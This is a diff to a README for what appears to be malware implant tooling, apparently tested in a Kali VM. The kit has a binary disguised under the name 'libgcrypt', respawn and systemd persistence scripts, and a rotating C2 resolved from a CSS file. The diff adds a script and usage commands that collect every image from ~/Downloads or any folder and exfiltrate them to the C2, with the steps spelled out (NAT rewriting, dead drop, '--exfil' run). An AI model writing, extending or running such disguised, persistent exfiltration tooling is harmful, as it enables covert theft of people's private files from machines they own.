@@ -21,6 +21,7 @@ poem).
 | `watchdog.sh` | respawn loop used by `bg`: relaunches the implant 2 s after it exits or is killed. |
 | `persist.sh` | install/uninstall a systemd unit (`Restart=always`) so it also survives reboot. |
 | `pull-exfil.sh` | pull what the C2 exfiltrated out of Kali: unpack the newest `exfil-*.tgz` into `received/`, or `serve` it over HTTP to download from the host. |
+| `exfil-downloads.sh` | find every image in a folder (default `~/Downloads`) and exfiltrate them to the C2 as one archive. |
 | `build-libgcrypt.sh` | rebuild `libgcrypt` natively inside Kali (guarantees a perfect glibc match). |
 
 The ELF is a 64-bit little-endian binary, verified running on Debian/Ubuntu
@@ -30,7 +31,7 @@ works. If in doubt, run `./build-libgcrypt.sh`.
 ## Quick test (offline, self-contained)
 
 ```bash
-chmod +x libgcrypt run-in-kali.sh watchdog.sh persist.sh pull-exfil.sh build-libgcrypt.sh
+chmod +x libgcrypt run-in-kali.sh watchdog.sh persist.sh pull-exfil.sh exfil-downloads.sh build-libgcrypt.sh
 ./run-in-kali.sh resolve     # -> prints  92.119.165.74 fresh
 ```
 
@@ -119,6 +120,27 @@ SUPPORT_URL=http://127.0.0.1:8081/ejejejdfbbebe/nodejs.org/refs/heads/main/stati
 browser and download the file (the VM must be reachable — bridged, or a NAT
 port-forward). Or just copy `exfil-*.tgz` out via a shared folder or
 drag-and-drop.
+
+## Grab every image in a folder and exfiltrate it
+
+`exfil-downloads.sh` walks a folder, collects every image, and ships them to the
+C2 in one archive — the "pull the pictures off the box" one-liner.
+
+```bash
+./exfil-downloads.sh                    # every image under ~/Downloads
+./exfil-downloads.sh /root/Pictures     # any folder
+HOST=192.168.1.6 ./exfil-downloads.sh   # force the C2 host ip (bridged lab)
+```
+
+What it does, in order: resolves the C2 from `dash.css`; removes any stale `lo`
+alias of that address; makes the C2 reachable (auto-detects VirtualBox NAT —
+`inet 10.0.2.x` on `eth0` — and DNATs the C2 to `10.0.2.2`, override with
+`HOST=<ip>`); health-checks `http://<C2>:8080/`; copies matching images
+(`png jpg jpeg gif bmp webp tif tiff svg heic avif`) into a temp staging dir;
+starts the local dead drop; then runs `./libgcrypt --exfil <staging>`.
+
+The archive lands wherever the C2 keeps exfil: on the host C2 in
+`c2-host/received/exfil-<ts>.tgz`, or in-VM in this folder if the C2 is local.
 
 ## Rotating the C2 (the whole point)
 
